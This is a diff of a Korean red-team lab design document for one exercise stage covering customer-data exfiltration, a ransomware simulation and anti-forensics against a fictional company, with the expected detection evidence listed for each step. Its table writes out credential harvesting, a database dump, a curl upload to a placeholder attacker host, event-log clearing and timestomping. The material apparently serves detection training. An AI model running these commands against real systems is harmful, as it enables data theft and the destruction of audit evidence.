@@ -1,6 +1,7 @@
 # 5단계 — 고객정보 유출 · 랜섬웨어 모사 · 안티포렌식 (③)
 
-> **담당:** R-ATK · **코드:** `attack/stage5-exfil-skylock/` (`exfil-shipment-recipients.sh`, `skylock-ransom-sim.ps1`, `antiforensics-sim.ps1`) · **ATT&CK:** T1005, T1213, T1560.001, T1048, T1041, T1486(모사), T1070.001, T1070.006
+> **담당:** R-ATK · **코드:** `attack/stage5-exfil-skylock/` (`exfil-shipment-recipients.sh`, `skylock-ransom-sim.ps1`, `antiforensics-sim.ps1`) · **근거:** `project-plan.md` §3 · **상태:** 설계 확정 (기준일 2026-12-07)
+> **ATT&CK:** T1005, T1213, T1560.001, T1048, T1041, T1486(모사), T1070.001, T1070.006
 
 ## 1. 목표와 성공 조건
 
@@ -26,7 +27,7 @@
 ```mermaid
 sequenceDiagram
   autonumber
-  participant A as 공격자 Domain Admin
+  participant A as 공격자 (SKY-DC01 DA 세션)
   participant H as SKY-DC01 (svc_backup 예약작업 D-39)
   participant DB as SKY-DB01
   participant FW as SKY-FW01
@@ -47,9 +48,9 @@ sequenceDiagram
 | 행위 ID | 행위 | 경로 | 비고 |
 | --- | --- | --- | --- |
 | A5-01 | DA 권한으로 `schtasks /query /tn "SkyLogis_DB_Backup" /xml` → `backup_admin` 평문 credential 확보 (D-39) | `SKY-DC01` | Sysmon 1 `schtasks.exe`, Security 4688 |
-| A5-02 | `SELECT * FROM shipment_recipients;` (또는 `mysqldump skylogis_db shipment_recipients`) | 출발 호스트 → `SKY-DB01:3306` | `general.log` 대량 SELECT |
+| A5-02 | `SELECT * FROM shipment_recipients;` (또는 `mysqldump skylogis_db shipment_recipients`) | `SKY-DC01`에서 `backup_admin`으로 `SKY-DB01:3306` 접속 (D-39) | `general.log` 대량 SELECT, 출발 IP `10.20.30.10` |
 | A5-03 | 덤프 압축 (`zip`/`tar`) | 출발 호스트 | T1560.001 |
-| A5-04 | `curl -X POST -F "file=@dump.zip" http://<Kali_IP>:<PORT>/upload` (D-40) | `SKY-DC01` → `SKY-FW01` → Kali | Suricata `ET POLICY` 대용량 HTTP 세션, filterlog 외부 전송, Sysmon 1 `curl.exe` |
+| A5-04 | `curl -X POST -F "file=@dump.zip" http://<Kali_IP>:<PORT>/upload` (D-40) | `SKY-DC01`(`10.20.30.10`) → `SKY-FW01` WAN → Kali | Suricata `DC` 대용량 HTTP 세션, filterlog 외부 전송, Sysmon 1 `curl.exe` |
 | A5-05 | `.SKYLOCK` 확장자 변경 스크립트 실행 + `README_SKYLOCK.txt` | `SKY-PC01` (및 공유 폴더) | Sysmon 11 대량 |
 | A5-06 | `wevtutil cl Security` / `System` / `Microsoft-Windows-Sysmon/Operational` | `SKY-PC01`, `SKY-DC01` | 1102, 104 — **Wazuh에는 이미 전송된 사본이 남음** |
 | A5-07 | 타임스톰핑 (`$STANDARD_INFORMATION` 시각 변경, 예: PowerShell `(Get-Item f).CreationTime = …`) | `SKY-PC01` | `$MFT` SI↔FN 불일치 |
